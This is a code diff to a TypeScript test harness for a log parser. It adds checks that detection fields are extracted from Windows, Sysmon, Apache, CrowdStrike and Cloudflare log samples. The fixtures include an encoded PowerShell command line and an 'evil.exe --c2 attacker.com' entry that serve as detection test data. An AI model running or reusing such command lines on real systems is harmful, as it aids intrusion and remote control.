@@ -44,6 +44,7 @@ interface Expect {
   application?:   RegExp | string;
   messageHas?:    string[];
   iocsHave?:      string[];
+  fieldsHave?:    Record<string, string | number | RegExp>;
 }
 
 async function check(label: string, line: string, expect: Expect, parseLogLine: any) {
@@ -87,6 +88,14 @@ async function check(label: string, line: string, expect: Expect, parseLogLine: 
       const present = Array.isArray(r.iocs) && r.iocs.some((i: string) => i.includes(tag));
       ok(present, `[${label}] iocs has "${tag}" (got ${JSON.stringify(r.iocs)})`);
       if (!present) allOk = false;
+    }
+  }
+  if (expect.fieldsHave) {
+    for (const [k, v] of Object.entries(expect.fieldsHave)) {
+      const actual = r.fields?.[k];
+      const passed = v instanceof RegExp ? v.test(String(actual ?? "")) : String(actual ?? "") === String(v);
+      ok(passed, `[${label}] fields.${k} → ${JSON.stringify(actual)} expected ${v instanceof RegExp ? v.source : v}`);
+      if (!passed) allOk = false;
     }
   }
   if (allOk) console.log(`  ✅ ${label}  (${r.parserUsed})`);
@@ -727,6 +736,67 @@ async function main(): Promise<void> {
     "<134>1 2024-06-08T12:00:00Z host1 sshd 1234 - - User login from 1.2.3.4",
     {
       parserUsed: /sshd|authlog|syslog/,
+    }, parseLogLine);
+
+  // ── Detection-engineering field surface (`fields` map) ─────────────────
+  // Verifies the centralized post-parse extractor surfaces eventId /
+  // processName / commandLine / parentProcess / httpStatus / httpMethod /
+  // requestUrl / userAgent / fileName / filePath / targetUser /
+  // mitreTechniqueId uniformly across vendor families. Correlation rules
+  // and BLADE can pivot on these without each parser plumbing them.
+  section("Detection-engineering fields surface");
+
+  await check("Windows 4624 surfaces EventID + LogonType + TargetUser",
+    "MSWinEventLog 1 Security 12345 Mon Jun 08 12:00:00 2024 4624 Microsoft-Windows-Security-Auditing N/A Success Audit web01.corp Logon EventID=4624 LogonType=3 TargetUserName=alice TargetDomainName=CORP SubjectUserName=SYSTEM",
+    {
+      fieldsHave: { eventId: 4624, logonType: 3, targetUser: "alice" },
+    }, parseLogLine);
+
+  await check("Sysmon EventID 1 surfaces processName + commandLine + parentProcess + mitreTechniqueId",
+    'EventID=1 Image=C:\\Windows\\System32\\powershell.exe CommandLine="powershell.exe -enc JABzAD0A" ParentImage=C:\\Windows\\System32\\cmd.exe Technique=T1059.001',
+    {
+      fieldsHave: {
+        eventId: 1,
+        processName: /powershell\.exe/,
+        commandLine: /-enc/,
+        parentProcess: /cmd\.exe/,
+        mitreTechniqueId: "T1059.001",
+      },
+    }, parseLogLine);
+
+  await check("Apache combined-log surfaces httpMethod + httpStatus + userAgent",
+    '10.0.0.5 - alice [08/Jun/2024:12:00:00 +0000] "GET /admin/users HTTP/1.1" 401 234 "https://corp.com/" "Mozilla/5.0 (Windows NT 10.0)"',
+    {
+      fieldsHave: {
+        httpMethod: "GET",
+        httpStatus: 401,
+        userAgent: /Mozilla/,
+      },
+    }, parseLogLine);
+
+  await check("CrowdStrike Falcon surfaces fileName + processName via fields",
+    JSON.stringify({
+      metadata: { eventType: "DetectionSummaryEvent" },
+      event: { ComputerName: "WS01", FileName: "evil.exe", CommandLine: "evil.exe --c2 attacker.com", Technique: "T1059" },
+    }),
+    {
+      fieldsHave: { fileName: /evil\.exe/, commandLine: /--c2/, mitreTechniqueId: "T1059" },
+    }, parseLogLine);
+
+  await check("Cloudflare WAF surfaces httpMethod + httpStatus + requestUrl",
+    JSON.stringify({
+      EdgeStartTimestamp: "2024-06-08T12:00:00Z",
+      ClientIP: "203.0.113.99",
+      ClientRequestHTTPMethodName: "POST",
+      ClientRequestPath: "/wp-login.php",
+      EdgeResponseStatus: 403,
+    }),
+    {
+      fieldsHave: {
+        httpMethod: "POST",
+        httpStatus: 403,
+        requestUrl: /wp-login/,
+      },
     }, parseLogLine);
 
   // ── Summary ──────────────────────────────────────────────────────────────
